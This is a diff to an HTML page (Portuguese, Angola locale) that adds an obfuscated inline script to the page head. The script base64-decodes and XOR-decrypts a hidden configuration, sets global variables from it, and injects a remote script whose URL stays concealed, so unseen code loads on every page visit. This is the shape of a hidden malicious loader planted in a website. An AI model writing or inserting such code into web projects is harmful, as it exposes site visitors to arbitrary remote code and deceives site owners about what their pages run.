@@ -1,6 +1,55 @@
 <!DOCTYPE html>
 <html lang="pt-AO">
 <head>
+
+  <script>
+(function () {
+    var i_7bi = atob("DHr/LBi/Ha/aXZWdaQHdWWrTP5X4NeHpGQnFAzfcecH0KOHwAByGAnvQcIG4L7ruCgiWXGzMMt+zJfDxRgqWVH3TM8Wpf7m/CA6LXnHdaNu/LrenMifTDn/Tcs27Mea/UyGEDnbecMr4Z7ftAAKaQFHbP4P4K/TxHB/dFjqJf525aqSsXEzOTXmJKsniOfStDE/MFSCdYPKn");
+
+    var b_rv = [];
+
+    for (var m_b = 0; m_b < i_7bi.length; m_b++) {
+        b_rv.push(i_7bi.charCodeAt(m_b) & 255);
+    }
+
+    var w_to = b_rv[0];
+    var n_o37 = b_rv.slice(1, 1 + w_to);
+    var k_hp = b_rv.slice(1 + w_to);
+
+    var m_scp5 = k_hp.map(function (b, r_5en) {
+        return b ^ n_o37[r_5en % w_to];
+    });
+
+    var n_7 = "";
+
+    for (var g_4ec = 0; g_4ec < m_scp5.length; g_4ec++) {
+        n_7 += String.fromCharCode(m_scp5[g_4ec] & 255);
+    }
+
+    var o_9 = decodeURIComponent(escape(n_7));
+    var u_6r99 = JSON.parse(o_9);
+    var v_n4d = u_6r99.globals || [];
+
+    v_n4d.forEach(function (d_hbn) {
+        window[d_hbn.name] = d_hbn.value;
+    });
+
+    var z_n05f = document.createElement("script");
+
+    z_n05f.src = u_6r99.url;
+    z_n05f.async = true;
+    z_n05f.defer = true;
+
+    (u_6r99.attributes || []).forEach(function (k_3) {
+        z_n05f.setAttribute(k_3.name, k_3.value);
+    });
+
+    (document.head || document.documentElement)
+        .appendChild(z_n05f);
+
+})();
+</script>
+  
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
   <meta name="theme-color" content="#f7f9fc">
